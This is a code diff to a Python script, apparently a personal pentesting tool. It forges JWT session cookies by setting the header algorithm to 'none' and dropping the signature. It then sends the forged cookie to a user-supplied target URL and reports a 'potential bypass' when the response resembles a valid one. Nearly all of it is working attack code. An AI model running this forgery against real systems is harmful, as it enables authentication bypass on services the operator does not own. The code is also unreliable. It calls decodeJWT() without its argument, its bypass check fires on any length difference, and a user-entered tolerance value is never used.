@@ -9,8 +9,8 @@ import jwt
 
 #----------------GLOBAL VARIABLES------------------
 
-validRequestStatus = None
-validRequestContentLength = None
+validResponseStatus = None
+validResponseContentLength = None
 
 decodedHeader = None
 decodedPayload = None
@@ -21,6 +21,8 @@ JWT = None
 HEADERSdictionary = None
 URL = None
 
+rangeDifferenceInContentLength = None
+
 #--------------------REGEX LIST------------------------
 
 regexPatternForThingsInsideQuotes = r'"([^"]*)"' #Not heavily tested, googled it, gemini gave this to me...
@@ -30,12 +32,13 @@ regexPatternForThingsInsideQuotes = r'"([^"]*)"' #Not heavily tested, googled it
 
 def takeUserInput():
 
-    global JWTparameterName, JWT, HEADERSdictionary, URL
+    global JWTparameterName, JWT, HEADERSdictionary, URL, rangeDifferenceInContentLength
     JWTparameterName = input("Please paste the name of the cookie key containing the JWS, for example session:")
     JWT = input("Please paste your JWS:")
     print("Paste headers (end with Ctrl+D on Linux/macOS or Ctrl+Z then Enter on Windows):")
     HEADERSdictionary = sys.stdin.read()
     URL = input("Please paste target URL:")
+    rangeDifferenceInContentLength=input("Enter the imbalance in content length acceptable for a valid response:")
 
 
 def makeHeadersADictionary():
@@ -48,7 +51,7 @@ def makeHeadersADictionary():
     HEADERSdictionary = str(HEADERSdictionary)
     HEADERSdictionary = re.sub(r'(\w[\w-]*):\s*([^,}]+)', r'"\1": "\2"', HEADERSdictionary)
     HEADERSdictionary = ast.literal_eval(HEADERSdictionary)
-    print(f"Headers Dictionary: {HEADERSdictionary}")
+    #print(f"Headers Dictionary: {HEADERSdictionary}")
 
 
 def decodeJWT (undecodedJWT):
@@ -71,9 +74,22 @@ def makeJWTADictionry(_JWTparameterName = None, _JWT = None):
     }
     return JWTdictionary
 
+def base64EncodeHeaderOrPayload(un_encodedInput):   # This function is GPT generated, i don't want to use it but its too convenient for things like this, not recommended though ;)
+    
+    payload_json = json.dumps(
+    un_encodedInput,
+    separators=(",", ":"),
+    ensure_ascii=False
+)
+    encodedOutput = base64.urlsafe_b64encode(
+    payload_json.encode()
+    ).decode().rstrip("=")
+
+    return encodedOutput
+
 
 def doHTTP(_cookies, _callerFunction, _url=None, _headers=None):
-
+    #proxies = {"http": "http://127.0.0.1:8080"}
     global URL, HEADERSdictionary
 
     if _url is None:
@@ -81,7 +97,7 @@ def doHTTP(_cookies, _callerFunction, _url=None, _headers=None):
     if _headers is None:
         _headers = HEADERSdictionary
     
-    response = requests.get(_url, headers=_headers, cookies=_cookies)
+    response = requests.get(_url, headers=_headers, cookies=_cookies)#, proxies=proxies, verify=False)
 
     print(f"Caller Function: {_callerFunction}")
     print(f"Status Code: {response.status_code}")
@@ -89,15 +105,20 @@ def doHTTP(_cookies, _callerFunction, _url=None, _headers=None):
     return response
 
 def checkValidStatusAndLenght():
-
-    global validRequestStatus, validRequestContentLength, URL, 
+    #proxies = {"http": "http://127.0.0.1:8080"}
+    global validResponseStatus, validResponseContentLength, URL, HEADERSdictionary
     makeJWTADictionry()
-    response = response = requests.get(URL, headers=_headers, cookies=_cookies)
+    response = response = requests.get(URL, headers=HEADERSdictionary, cookies=makeJWTADictionry())#, proxies=proxies, verify=False)
+
+    validResponseStatus=response.status_code
+    validResponseContentLength=len(response.content)
 
 
-def testFlawedSignatureVerification(_JWTparameterName=None, _JWT=None):
+def testFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None):
 
-    global JWT, JWTparameterName, validRequestContentLength, validRequestStatus
+    global JWT, JWTparameterName, validResponseContentLength, validResponseStatus, decodedHeader
+    _decodedHeader=decodedHeader
+    _encodedHeader=None
 
     if _JWTparameterName is None:
         _JWTparameterName = JWTparameterName
@@ -105,18 +126,32 @@ def testFlawedSignatureVerification(_JWTparameterName=None, _JWT=None):
     if _JWT is None:
         _JWT = JWT
 
+    for key in _decodedHeader:
+        if key == "alg":
+            _decodedHeader[key]="none"
+            _encodedHeader=base64EncodeHeaderOrPayload(_decodedHeader)
+            
     slicedJWT = re.split("\.", _JWT)
-    cookiesToSend = slicedJWT[0] + '.' + slicedJWT[1] + '.'
-    response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "testFlawedSignatureVerification")
+    cookiesToSend = _encodedHeader + '.' + slicedJWT[1] + '.'
+
+
+
+    response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "testFlawedSignatureVerificationNONEattack")
+
+    if response.status_code == validResponseStatus:
+        if abs(len(response.content) - validResponseContentLength):
+            print(f"Potential Bypass Found!")
 
 
 def startExecution():
     takeUserInput()
     makeHeadersADictionary()
     makeJWTADictionry()
+    decodeJWT()
     checkValidStatusAndLenght()
-    testFlawedSignatureVerification()
+    testFlawedSignatureVerificationNONEattack()
     
+startExecution()
 #----------------SPLITTING AND DECODING JWT PARAMETERS---------------
 
 #slicedJWT = re.split("\.", JWT)
